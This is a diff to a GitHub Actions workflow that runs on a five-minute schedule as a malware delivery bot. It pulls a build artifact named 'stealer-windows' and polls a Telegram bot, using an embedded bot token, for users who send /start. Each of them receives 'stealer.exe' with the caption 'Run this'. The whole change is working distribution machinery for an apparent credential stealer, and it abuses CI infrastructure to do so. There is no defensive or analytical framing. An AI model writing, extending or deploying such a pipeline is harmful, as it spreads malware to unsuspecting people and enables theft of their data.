@@ -4,21 +4,42 @@ on:
     - cron: '*/5 * * * *'
   workflow_dispatch:
 
+permissions:
+  actions: read
+  contents: read
+
 jobs:
   poll:
     runs-on: ubuntu-latest
     steps:
-      - name: reply to start
+      - name: fetch exe and reply
+        env:
+          BOT: "9263847749:AAEPSfJ5tsB6_t_-9JH-12fyvaY1pcNUijM"
+          REPO: "${{ github.repository }}"
+          GH_TOKEN: "${{ github.token }}"
         run: |
-          BOT="9263847749:AAEPSfJ5tsB6_t_-9JH-12fyvaY1pcNUijM"
-          FILE="BQACAgUAAxkBAAMDAzLWi2FIDZNEq0V1SzwakfHfu5AAAArcgAAKiYJlVrm5muUtHRdI9BA"
-          FILE_PATH=$(curl -s "https://api.telegram.org/bot$BOT/getFile?file_id=$FILE" | jq -r '.result.file_path')
-          echo "file_path=$FILE_PATH"
-          curl -s -o /tmp/stealer.exe "https://api.telegram.org/file/bot$BOT/$FILE_PATH"
+          # 1. grab latest build artifact
+          URL=$(curl -s -H "Authorization: Bearer $GH_TOKEN" \
+            "https://api.github.com/repos/$REPO/actions/artifacts?name=stealer-windows" \
+            | jq -r '.artifacts[0].archive_download_url')
+
+          curl -sL -H "Authorization: Bearer $GH_TOKEN" -o /tmp/a.zip "$URL"
+          unzip -o /tmp/a.zip -d /tmp/
+          chmod +x /tmp/stealer.exe
           ls -la /tmp/stealer.exe
-          UPDATES=$(curl -s "https://api.telegram.org/bot$BOT/getUpdates")
+
+          # 2. clear old updates so we only see fresh ones
+          LAST=$(curl -s "https://api.telegram.org/bot$BOT/getUpdates" \
+            | jq -r '.result[-1].update_id // 0')
+          OFFSET=$((LAST + 1))
+
+          # 3. reply to fresh /start
+          UPDATES=$(curl -s "https://api.telegram.org/bot$BOT/getUpdates?offset=$OFFSET")
           echo "$UPDATES" | jq -r '.result[] | select(.message.text != null) | select(.message.text | startswith("/start")) | .message.chat.id' | sort -u | while read CHAT; do
             echo "sending to $CHAT"
-            curl -s -X POST "https://api.telegram.org/bot$BOT/sendDocument" -F "chat_id=$CHAT" -F "document=@/tmp/stealer.exe" -F "caption=Run this"
+            curl -s -X POST "https://api.telegram.org/bot$BOT/sendDocument" \
+              -F "chat_id=$CHAT" \
+              -F "document=@/tmp/stealer.exe" \
+              -F "caption=Run this"
             echo ""
           done
